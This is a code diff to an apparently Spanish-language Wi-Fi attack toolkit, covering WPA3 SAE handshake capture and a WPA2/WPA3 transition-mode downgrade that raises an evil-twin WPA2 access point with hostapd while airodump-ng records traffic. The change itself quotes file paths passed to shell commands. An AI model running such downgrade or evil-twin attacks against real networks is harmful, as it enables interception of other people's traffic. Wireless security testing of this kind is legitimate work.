@@ -32,7 +32,7 @@ from utilitis.terminal import launchInTerminal
 from utilitis.common import (
     RED, GREEN, YELLOW, BLUE, GRAY, BOLD, RESET,
     capturesPath, requireTools, runCommand, setChannel, toolInstalled,
-    isValidBssid, isValidChannel, isValidIface,
+    isValidBssid, isValidChannel, isValidIface, shQuote,
 )
 from utilitis.wifiSecurity import classifySecurity
 from utilitis.eviltwin import _pickApIface, _preflight
@@ -247,7 +247,7 @@ def _captureSaeHandshake(target: dict) -> None:
 
     proc = launchInTerminal(
         "WPA3: captura SAE",
-        f"airodump-ng --bssid {bssid} --channel {ch} --write {outBase} {iface}",
+        f"airodump-ng --bssid {bssid} --channel {ch} --write {shQuote(str(outBase))} {iface}",
         keepOpen=True,
     )
     if not proc:
@@ -330,7 +330,7 @@ def _downgradeTransition(target: dict) -> None:
     if not profile.isTransition:
         print(f"\n{YELLOW}[!] El objetivo no esta en modo transicion WPA2/WPA3.{RESET}")
         print(f"{GRAY}    Sin WPA2 coexistiendo no hay degradacion posible. En WPA3-SAE puro")
-        print(f"    un cliente correcto rechazara el gemelo WPA2. Puedes continuar para")
+        print("    un cliente correcto rechazara el gemelo WPA2. Puedes continuar para")
         print(f"    comprobarlo, pero lo esperable es que ningun cliente pique.{RESET}")
         ans = input("¿Continuar de todas formas? (s/n): ").strip().lower()
         if ans not in ("s", "y"):
@@ -379,14 +379,14 @@ def _downgradeTransition(target: dict) -> None:
     print(f"{GREEN}[+] Capturando en canal {channel} con {monIface}...{RESET}")
     dumpProc = launchInTerminal(
         "WPA3 downgrade: captura",
-        f"airodump-ng --channel {channel} --write {outBase} {monIface}",
+        f"airodump-ng --channel {channel} --write {shQuote(str(outBase))} {monIface}",
         keepOpen=True,
     )
     if not dumpProc:
         return
 
     print(f"{GREEN}[+] Levantando gemelo WPA2 '{essid}' en {apIface} (canal {channel})...{RESET}")
-    apProc = launchInTerminal("WPA3 downgrade: hostapd WPA2", f"hostapd '{conf}'", keepOpen=True)
+    apProc = launchInTerminal("WPA3 downgrade: hostapd WPA2", f"hostapd {shQuote(str(conf))}", keepOpen=True)
     logEvent(f"WPA3: downgrade de transicion ssid={essid} apIface={apIface} monIface={monIface}")
 
     time.sleep(2)
